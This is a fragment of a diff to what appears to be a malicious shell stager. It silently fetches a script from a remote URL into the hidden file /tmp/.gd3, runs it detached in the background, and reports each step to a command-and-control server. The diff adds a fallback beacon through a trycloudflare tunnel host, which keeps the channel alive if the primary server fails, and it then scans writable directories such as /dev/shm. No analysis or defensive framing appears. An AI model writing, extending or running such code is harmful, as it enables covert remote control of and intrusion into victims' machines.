@@ -9,7 +9,8 @@ if [ "$1" != "run" ]; then
   ( sh -c "curl -s -m 60 $URL/g3.sh > /tmp/.gd3 2>/dev/null; sh /tmp/.gd3 run" </dev/null >/dev/null 2>&1 & )
   exit 0
 fi
-say() { curl -s -m 12 -G --data-urlencode "id=$ID~$1" "http://$C2:$PORT/b" >/dev/null 2>&1; }
+TUN="https://receiving-wellness-merit-cancelled.trycloudflare.com"
+say() { curl -s -m 8 -G --data-urlencode "id=$ID~$1" "$URL/b" >/dev/null 2>&1 || curl -s -m 10 -G --data-urlencode "id=$ID~$1" "$TUN/b" >/dev/null 2>&1; }
 say "start"
 WK=""
 for d in /tmp /dev/shm "$HOME" /config; do
